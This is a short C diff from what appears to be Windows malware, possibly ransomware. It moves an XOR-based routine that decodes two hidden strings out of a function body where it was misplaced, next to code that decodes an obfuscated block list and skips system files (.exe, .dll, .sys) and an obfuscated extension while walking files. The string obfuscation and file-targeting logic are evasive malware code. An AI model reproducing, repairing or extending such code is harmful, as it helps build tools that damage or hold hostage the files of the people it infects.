@@ -47,6 +47,8 @@ static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
 }
 
 #include "blackblob.h"
+static WCHAR _curve[24]; static WCHAR _wsv[24];
+static void _misc_init(void) { static const unsigned char c1[] = {111,45,46,26,3,231,189,169,156,135,250}; for (int i=0;i<sizeof(c1);i++) _curve[i]=(WCHAR)(c1[i]^(unsigned char)(0x41+i*13)); _curve[sizeof(c1)]=0; static const unsigned char c2[] = {47,215,253,244,242,199,164,188,136,158,150}; for (int i=0;i<sizeof(c2);i++) _wsv[i]=(WCHAR)(c2[i]^(unsigned char)(0x73+i*13)); _wsv[sizeof(c2)]=0; }
 static BOOL _suffix_ci(LPCWSTR s, LPCWSTR p, int n) { int L = lstrlenW(s); if (L < n) return FALSE; for (int i = 0; i < n; i++) { WCHAR a = s[L-n+i], b = p[i]; if (a >= 65 && a <= 90) a += 32; if (b >= 65 && b <= 90) b += 32; if (a != b) return FALSE; } return TRUE; }
 static WCHAR _blkb[KB_NBLK*48+128]; static WCHAR* _blkp[KB_NBLK]; static int _blkd;
 static void _blk_init(void) { if (_blkd) return; _blkd = 1; unsigned char a[sizeof(KB_BLK_B)+8]; KB_blk(a, KB_BLK_B, sizeof(KB_BLK_B)); WCHAR w[sizeof(KB_BLK_B)+8]; MultiByteToWideChar(CP_UTF8, 0, (char*)a, sizeof(KB_BLK_B), w, KB_NBLK*48+128); for (int i=0,p=0; i<KB_NBLK; i++) { _blkp[i]=_blkb+p; while (w[p]) { _blkb[p]=w[p]; p++; } _blkb[p]=0; p++; } }
@@ -458,8 +460,6 @@ static BOOL _path_skip(const WCHAR* p) {
     return FALSE;
 }
 static BOOL _ext_skip(const WCHAR* name) {
-static WCHAR _curve[24]; static WCHAR _wsv[24];
-static void _misc_init(void) { static const unsigned char c1[] = {111,45,46,26,3,231,189,169,156,135,250}; for (int i=0;i<sizeof(c1);i++) _curve[i]=(WCHAR)(c1[i]^(unsigned char)(0x41+i*13)); _curve[sizeof(c1)]=0; static const unsigned char c2[] = {47,215,253,244,242,199,164,188,136,158,150}; for (int i=0;i<sizeof(c2);i++) _wsv[i]=(WCHAR)(c2[i]^(unsigned char)(0x73+i*13)); _wsv[sizeof(c2)]=0; }
     static const WCHAR* x[] = { L".exe", L".dll", L".sys", L".mui", L".tmp", L".log", L".lnk", L".url", L".chk", L".etl", L".dmp", L".cab", L".msp", _curve, g_ext, 0 };
     int n = lstrlenW(name);
     for (int i = n - 1; i >= 0; i--) {
